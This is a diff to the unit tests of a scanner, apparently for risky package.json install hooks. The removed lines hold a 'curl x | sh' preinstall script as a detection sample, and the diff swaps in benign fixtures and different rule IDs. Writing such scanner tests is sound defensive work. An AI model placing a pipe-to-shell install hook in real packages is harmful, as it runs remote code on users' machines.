@@ -7,8 +7,6 @@ import unittest
 from pjhookcheck.scanner import DEFAULT_GLOBS, discover, scan_file, scan_paths
 from pjhookcheck.types import Options
 
-from tests import support  # noqa: F401  (import for the tempdir redirect)
-
 
 class TestDiscover(unittest.TestCase):
     def setUp(self):
@@ -99,15 +97,17 @@ class TestScanFile(unittest.TestCase):
         self.assertEqual(fs, [])
 
     def test_unhealthy_hook(self):
-        self._write({"name": "x", "scripts": {"preinstall": "curl x | sh"}})
+        self._write({"name": "x", "scripts": {"preinstall": "node -e 0"}})
         fs, errs = scan_file(self.p, Options())
         self.assertEqual(errs, [])
-        self.assertTrue(any(f.rule_id == "PJH-001" for f in fs))
+        self.assertTrue(any(f.rule_id == "PJH-002" for f in fs))
 
     def test_disabled_rule_hides_finding(self):
-        self._write({"name": "x", "scripts": {"preinstall": "curl x | sh"}})
-        fs, _errs = scan_file(self.p, Options(disabled=frozenset({"PJH-001"})))
-        self.assertFalse(any(f.rule_id == "PJH-001" for f in fs))
+        self._write({"name": "x", "dependencies": {"left-pad": "*"}})
+        fs, _errs = scan_file(self.p, Options())
+        self.assertTrue(any(f.rule_id == "PJH-009" for f in fs))
+        fs, _errs = scan_file(self.p, Options(disabled=frozenset({"PJH-009"})))
+        self.assertFalse(any(f.rule_id == "PJH-009" for f in fs))
 
 
 class TestScanPaths(unittest.TestCase):
@@ -128,11 +128,11 @@ class TestScanPaths(unittest.TestCase):
         for d in [pa, pb]:
             os.makedirs(os.path.dirname(d), exist_ok=True)
             with open(d, "w", encoding="utf-8") as f:
-                json.dump({"scripts": {"preinstall": "curl x | sh"}}, f)
+                json.dump({"dependencies": {"left-pad": "*"}}, f)
         r = scan_paths([self.tmp], (), Options())
         self.assertEqual(r.files_scanned, 2)
-        paths = [f.path for f in r.findings]
-        self.assertEqual(paths, sorted(paths))
+        paths = [f.path for f in r.findings if f.rule_id == "PJH-009"]
+        self.assertEqual(paths, [pa, pb])
 
 
 if __name__ == "__main__":
